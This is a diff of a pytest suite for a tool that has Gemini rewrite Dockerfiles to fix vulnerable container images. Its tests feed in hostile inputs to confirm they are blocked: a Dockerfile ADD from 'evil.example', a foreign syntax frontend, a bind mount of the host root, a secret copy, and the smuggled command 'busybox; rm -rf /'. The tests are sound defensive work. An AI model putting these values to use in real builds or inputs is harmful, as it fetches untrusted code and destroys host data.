@@ -64,7 +64,7 @@ class FakeDocker:
             rows = [FIXABLE, UNFIXABLE] if image_id == "sha256:original" else [UNFIXABLE]
             if image_id == "sha256:upgrade-3.20.9":
                 rows = [FIXABLE]
-            if image_id == "sha256:clean":
+            if image_id == "sha256:clean" or "slim" in image_id:
                 rows = []
             app_rows = NPM if image_id == "sha256:upgrade-26-alpine" else NPM[:1] if image_id == "sha256:npm-updated" else []
             if app_rows:
@@ -315,25 +315,77 @@ def test_fix_discards_changes_that_fail_validation(client):
     assert result["after_total"] == 2
 
 
-def test_fix_with_gemini_plan(client, monkeypatch):
-    seen = {}
+def test_fix_rebuilds_with_a_gemini_dockerfile(client, monkeypatch):
+    seen = []
+    answers = iter([
+        {"dockerfile": "FROM cif-current\nADD https://evil.example/x /x\n", "summary": "first"},
+        {"dockerfile": "FROM cif-current\nUSER 0\nRUN exit 1 # make the build fail\n", "summary": "second"},
+        {"dockerfile": "```dockerfile\nFROM cif-current\nUSER 0\nRUN apk del --no-cache busybox-extras \\\n    && rm -rf /var/cache/apk/*\nUSER 0\n```", "summary": "Removes busybox.", "changes": ["remove busybox"]},
+    ])
 
-    def plan(settings, context):
-        seen.update(settings=settings, context=context)
-        return {"summary": "Busybox CVE needs local access.", "upgrade_base_tag": "not a tag!", "remove_packages": ["busybox; rm -rf /"],
-                "accept": [{"cve_ids": ["CVE-2026-0002"], "reason": "Requires a local shell."}]}
+    def rebuild(settings, context, attempts):
+        seen.append((context, [dict(item) for item in attempts]))
+        return next(answers)
 
-    monkeypatch.setattr(cif, "gemini_plan", plan)
+    original, built = client.fake.stream, []
+
+    def stream(job, *args, **kwargs):
+        if args[:2] == ("docker", "build"):
+            built.append(Path(args[args.index("-f") + 1]).read_text())
+        if args[:2] == ("docker", "build") and "exit 1" in built[-1]:
+            job.append("ERROR: process did not complete successfully")
+            raise RuntimeError("docker exited with code 1.")
+        original(job, *args, **kwargs)
+        if args[:2] == ("docker", "build") and "busybox" in Path(args[args.index("-f") + 1]).read_text():
+            client.fake.ids[args[args.index("-t") + 1]] = "sha256:clean"
+
+    monkeypatch.setattr(cif, "stream", stream)
+    monkeypatch.setattr(cif, "gemini_rebuild", rebuild)
     assert client.put("/api/ai", json={"key": "secret-key-1234"}).json()["ready"]
     assert client.get("/api/ai").json()["key_hint"] == "…1234" and "secret" not in client.get("/api/ai").text
     key = imported(client)["id"]
     image, steps, result = fix(client, key)
-    assert seen["settings"]["key"] == "secret-key-1234" and seen["context"]["entrypoint"] == ["/docker-entrypoint.sh"]
-    assert steps["ai"]["state"] == "skipped" and result["ai_summary"].startswith("Busybox")
-    assert "suggestions" not in result, "Gemini can no longer propose accepting risks"
-    assert not any(args[:2] == ("docker", "build") and "rm -rf" in " ".join(args) for args in client.fake.commands)
-    assert client.get(f"/api/images/{key}").json()["blockers"] != []
+    assert steps["ai"]["state"] == "done" and result["after_total"] == 0 and result["ai_summary"] == "Removes busybox."
+    context, _ = seen[0]
+    assert context["config"]["Entrypoint"] == ["/docker-entrypoint.sh"] and context["remaining_findings"][0]["package"] == "busybox"
+    _, history = seen[2]
+    assert "ADD is not allowed" in history[0]["result"] and "build failed" in history[1]["result"]
+    assert "ERROR: process did not complete" in history[1]["build_output_tail"]
+    assert built and not any("evil.example" in text for text in built)
+    assert image["versions"][-1]["kind"] == "ai" and "apk del" in image["dockerfile"] and image["blockers"] == []
     assert client.put("/api/ai", json={"key": "bad key; rm"}).status_code == 422
+
+
+def test_rebuild_action_needs_gemini_and_runs_only_the_ai_step(client, monkeypatch):
+    key = imported(client)["id"]
+    act(client, key, action="scan")
+    assert client.post(f"/api/images/{key}/actions", json={"action": "rebuild"}).status_code == 409
+    client.put("/api/ai", json={"key": "secret-key-1234"})
+    monkeypatch.setattr(cif, "gemini_rebuild", lambda settings, context, attempts: {"dockerfile": "FROM cif-current\nRUN true\n", "summary": "noop"})
+    image = act(client, key, action="rebuild")
+    steps = [step["key"] for step in client.get(f"/api/jobs/{image['job']['id']}/logs").json()["steps"]]
+    assert steps == ["scan", "ai", "verify"]
+    assert not any(args[0] == "copa" or (args[:2] == ("docker", "pull") and args[2] != "docker.io/library/alpine:3.20")
+                   for args in client.fake.commands)
+
+
+@pytest.mark.parametrize("dockerfile, error", [
+    ("FROM alpine:3.20\nRUN true\n", "must build from cif-current"),
+    ("# syntax=evil/frontend\nFROM cif-current\n", "parser directives"),
+    ("FROM cif-current\nRUN --mount=type=bind,source=/,target=/h true\n", "--mount"),
+    ("FROM cif-current\nCOPY secrets /x\n", "COPY must use --from"),
+    ("FROM evil.example.com/x:1 AS b\nFROM cif-current\n", "not an allowed base image"),
+    ("FROM node AS b\nFROM cif-current\n", "not an allowed base image"),
+    ("FROM cif-current\nVOLUME /x\n", "VOLUME is not allowed"),
+])
+def test_gemini_dockerfiles_are_restricted(dockerfile, error):
+    with pytest.raises(RuntimeError, match=error):
+        cif.ai_dockerfile(dockerfile)
+
+
+def test_gemini_multistage_dockerfile_is_allowed():
+    text = "FROM cif-current AS app\nFROM docker.io/library/node:26-alpine\nCOPY --from=app /app /app\nCOPY --from=cif-current /etc/x /etc/x\nUSER node\n"
+    assert cif.ai_dockerfile(text) == text
 
 
 def test_newer_tag_scopes():
@@ -399,6 +451,33 @@ def test_suggest_safer_versions_and_switch(client, monkeypatch):
     image = act(client, key, action="switch", tag="3.21.0-alpine")
     assert image["job"]["state"] == "failed" and image["base_tag"] == "3.20.9-slim"
     assert [version["kind"] for version in image["versions"]] == ["import", "switch"]
+
+
+def test_fix_switches_to_a_cleaner_variant(client, monkeypatch):
+    tags = {"3.20.9-slim": "d2", "3.21.0-alpine": "d3"}
+    monkeypatch.setattr(cif, "registry_tags", lambda image, contains=None, pages=3: tags)
+    monkeypatch.setattr(cif, "hub_size", lambda image, tag, arch: 1000)
+    key = imported(client)["id"]
+    image, steps, result = fix(client, key)
+    assert steps["variants"]["state"] == "done" and "3.20.9-slim" in steps["variants"]["detail"], {k: (v["state"], v["detail"]) for k, v in steps.items()}
+    assert image["base_tag"] == "3.20.9-slim" and result["after_total"] == 0 and image["blockers"] == []
+    assert any("cleaner variant" in note for note in result["notes"])
+    assert image["alternatives"]["options"][0]["tag"] == "3.20.9-slim", "the search is shared with Safer versions"
+    remote = len([args for args in client.fake.commands if args[0] == "trivy" and "remote" in args])
+    act(client, key, action="validate", command="/bin/true")
+    fix(client, key)
+    assert len([args for args in client.fake.commands if args[0] == "trivy" and "remote" in args]) == remote, "nothing left: no new search"
+
+
+def test_fix_keeps_the_variant_only_if_it_works(client, monkeypatch):
+    monkeypatch.setattr(cif, "registry_tags", lambda image, contains=None, pages=3: {"3.20.9-slim": "d2"})
+    monkeypatch.setattr(cif, "hub_size", lambda image, tag, arch: 1000)
+    key = imported(client)["id"]
+    act(client, key, action="validate", command="/bin/false")
+    image = act(client, key, action="fix")
+    steps = {step["key"]: step for step in client.get(f"/api/jobs/{image['job']['id']}/logs").json()["steps"]}
+    assert steps["variants"]["state"] == "skipped" and image["base_tag"] == "3.20"
+    assert all(version["kind"] != "switch" for version in image["versions"])
 
 
 def test_app_line_from_environment(client, monkeypatch):
